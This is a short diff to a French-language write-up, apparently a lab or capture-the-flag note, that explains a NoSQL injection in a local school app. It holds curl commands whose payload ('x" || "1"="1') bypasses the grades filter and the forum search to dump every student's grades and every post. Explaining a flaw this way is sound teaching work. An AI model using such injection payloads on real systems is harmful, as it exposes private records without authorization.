@@ -10,7 +10,7 @@ filtre (une injection de type NoSQL).
 ## Comment la faille fonctionne
 ```bash
 # sortir du filtre -> dump de toutes les notes, quel que soit l'étudiant
-curl -s --get "http://localhost:4942/api/grades" \
+curl -s -b "session=<session valide>" --get "http://localhost:4942/api/grades" \
      --data-urlencode 'student=x" || "1"="1'
 # recherche du forum : le même tour renvoie tous les posts
 curl -s --get "http://localhost:4942/forum" \
